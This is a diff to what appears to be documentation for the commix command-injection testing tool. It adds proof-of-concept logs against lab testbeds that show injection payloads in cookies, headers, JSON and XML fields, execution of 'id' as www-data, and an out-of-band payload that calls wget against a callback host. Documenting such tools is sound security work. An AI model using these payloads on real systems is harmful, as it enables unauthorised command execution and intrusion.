@@ -36,6 +36,21 @@ Each example includes:
 - The vulnerable target endpoint or parameter.
 - The exact command used to exploit the vulnerability.
 
+Every run that finds something ends the same way: the injection point(s), and then what the target
+was worked out to be - the shell that ran the payload, the technology the response headers named,
+and the operating system. All three were settled by requests the detection had to send anyway, so
+none of it costs a request, and a line whose answer was never learned is left out rather than
+guessed at:
+
+```text
+[08:32:49] [info] Fetching the target environment.
+web application technology: 'Apache 2.4.7, PHP 5.5.9'
+command shell: 'POSIX'
+```
+
+Nothing is enumerated on its own: `--current-user`, `--hostname`, `--sys-info` and the rest run
+only when they are asked for.
+
 ---
 
 #### 1. [Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
@@ -265,10 +280,10 @@ python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=12
 
 Shellshock-vulnerable CGI endpoint
 
-Commix can directly exploit `Bash` environment variable injection vulnerabilities (commonly known as `Shellshock`) using the `--shellshock` switch. This allows detection and exploitation of affected targets by injecting payloads through vulnerable HTTP headers or parameters that influence Bash environment variables.
+Commix can directly exploit `Bash` environment variable injection vulnerabilities (commonly known as `Shellshock`) using the `--module=shellshock` option. This allows detection and exploitation of affected targets by injecting payloads through vulnerable HTTP headers or parameters that influence Bash environment variables.
 
 ```bash  
-python commix.py --url="http://192.168.178.4/cgi-bin/status/" --shellshock
+python commix.py --url="http://192.168.178.4/cgi-bin/status/" --module=shellshock
 ```
 
 ---
@@ -283,6 +298,17 @@ python commix.py --url="http://commix-testbed/scenarios/cookie/cookie(classic).p
 --cookie="addr=127.0.0.1"
 ```
 
+**PoC (verified against `http://localhost:8081`):** The `addr` cookie is the injection point; adding
+`--os-cmd="id"` to the command above confirms exploitation:
+
+```text
+[08:07:02] [info] Setting Cookie parameter 'addr' for tests.
+[08:07:14] [info] Cookie parameter 'addr' appears to be injectable via results-based classic command injection technique.
+  * Payload: 127.0.0.1;echo XOREDI$((25+99))$(echo XOREDI)XOREDI;
+[08:07:14] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
 ---
 
 #### 10. Example against [commix-testbed (user-agent)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/user-agent/ua(classic).php)
@@ -293,6 +319,16 @@ This example demonstrates exploiting a classic injection vulnerability in the `U
 python commix.py --url="http://commix-testbed/scenarios/user-agent/ua(classic).php" \
 --level=3 \
 -p user-agent
+```
+
+**PoC (verified against `http://localhost:8081`):** The `User-Agent` header is the injection point;
+adding `--os-cmd="id"` to the command above confirms exploitation:
+
+```text
+[08:07:27] [info] User-Agent HTTP Header appears to be injectable via results-based classic command injection technique.
+  * Payload: commix/v4.2.dev177 (https://commixproject.com)';echo JDODVG$((68+23))$(echo JDODVG)JDODVG;'
+[08:07:27] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
 ---
@@ -307,6 +343,16 @@ python commix.py --url="http://commix-testbed/scenarios/referer/referer(classic)
 -p referer
 ```
 
+**PoC (verified against `http://localhost:8081`):** The `Referer` header is the injection point;
+adding `--os-cmd="id"` to the command above confirms exploitation:
+
+```text
+[08:07:30] [info] Referer HTTP Header appears to be injectable via results-based classic command injection technique.
+  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo YIYXKY$((0+50))$(echo YIYXKY)YIYXKY;'
+[08:07:30] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
 ---
 
 #### 12. [Flick 2](https://www.vulnhub.com/entry/flick-2,122/)
@@ -316,7 +362,7 @@ Commix supports injecting payloads into custom HTTP headers, including authentic
 ```bash  
 python commix.py --url="https://192.168.2.12/do/cmd/*" \
 --headers="X-UUID:commix\nX-Token:dTGzPdMJlOoR3CqZJy7oX9JU72pvwNEF" \
---tamper=base64encode
+--param-encoding=base64
 ```
 
 ---
@@ -328,6 +374,16 @@ Commix automatically detects `JSON` content in the request body and targets spec
 ```bash  
 python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic_json.php" \
 --data='{"addr":"127.0.0.1","name":"ancst"}'
+```
+
+**PoC (verified against `http://localhost:8081`):** The JSON body's `addr` field is the injection
+point; adding `--os-cmd="id"` to the command above confirms exploitation:
+
+```text
+[08:07:44] [info] POST JSON parameter 'addr' appears to be injectable via results-based classic command injection technique.
+  * Payload: ;echo PJJJZW$((12+94))$(echo PJJJZW)PJJJZW;
+[08:07:44] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
 ---
@@ -364,6 +420,16 @@ Commix supports injecting payloads into `XML` data sent in the request body. Thi
 ```bash  
 python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic_xml.php" \
 --data='<?xml version="1.0" encoding="UTF-8"?><ping><addr>127.0.0.1</addr><count>4</count></ping>'
+```
+
+**PoC (verified against `http://localhost:8081`):** The `<addr>` element is the injection point;
+adding `--os-cmd="id"` to the command above confirms exploitation:
+
+```text
+[08:07:56] [info] POST SOAP/XML parameter 'addr' appears to be injectable via results-based classic command injection technique.
+  * Payload: VPQ;echo GFKTCW$((43+38))$(echo GFKTCW)GFKTCW;
+[08:07:56] [info] Executing operating system command: 'id'.
+execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
 ---
@@ -416,6 +482,9 @@ Identified the following injection point with a total of 12 HTTP(S) requests:
   * Technique: Out-of-band (HTTPS)
   * Type: Blind command injection
   * Payload: DDM;wget -qO- https://s43o1hxvenmafqna7iyj8l46gv6mkprhw.oast.fun/DXKXBC$((1482+2187))DXKXBC;
+[09:34:24] [info] Fetching the target environment.
+web application technology: 'Apache 2.4.7, PHP 5.5.9'
+command shell: 'POSIX'
 [09:34:24] [info] Re-run with the '--os-shell' switch to access a command shell.
 ```
 
